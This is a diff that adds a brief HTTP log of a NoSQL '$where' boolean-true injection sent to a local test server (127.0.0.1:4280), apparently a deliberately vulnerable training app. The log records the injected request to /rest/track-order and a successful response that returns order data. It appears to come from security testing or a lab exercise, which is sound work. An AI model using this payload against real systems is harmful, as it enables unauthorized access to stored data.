@@ -1,0 +1,11 @@
+# 2026-11-26T09:12:18.528678+00:00  target=http://127.0.0.1:4280
+# $where boolean-true injection
+> GET http://127.0.0.1:4280/rest/track-order/'%7C%7C'a'=='a
+> User-Agent: python-requests/2.34.2
+> Accept-Encoding: gzip, deflate
+> Accept: */*
+> Connection: keep-alive
+
+< HTTP 200  (0.031s)
+<
+{"status":"success","data":[{"orderId":"aa"}]}
